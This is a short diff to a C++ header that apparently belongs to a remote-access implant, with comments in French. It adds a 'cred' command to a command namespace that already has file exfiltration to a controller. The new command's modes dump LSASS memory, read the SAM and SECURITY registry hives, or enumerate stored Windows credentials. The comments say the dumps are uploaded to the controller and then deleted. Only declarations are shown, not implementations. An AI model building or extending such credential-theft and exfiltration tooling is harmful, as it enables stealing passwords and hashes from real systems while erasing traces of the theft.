@@ -62,4 +62,12 @@ std::string exec(Session& session, const std::string& args);
 // Exfiltre un fichier vers le controleur en chunks Base64.
 std::string upload   (Session& session, const std::string& args);
 
+// --- credential access (T1003.001, T1003.002, T1555) ----------------------
+// cred [--mode=classic|stealth|list]
+//   classic : MiniDumpWriteDump sur LSASS (LocalSystem requis)
+//   stealth : lecture registre SAM/SECURITY (LocalSystem requis)
+//   list    : CredEnumerate (contexte utilisateur, aucun privilege)
+// En mode Classic/Stealth, l'artefact est uploade via `upload` puis supprime.
+std::string cred(Session& session, const std::string& args);
+
 }  // namespace cmd
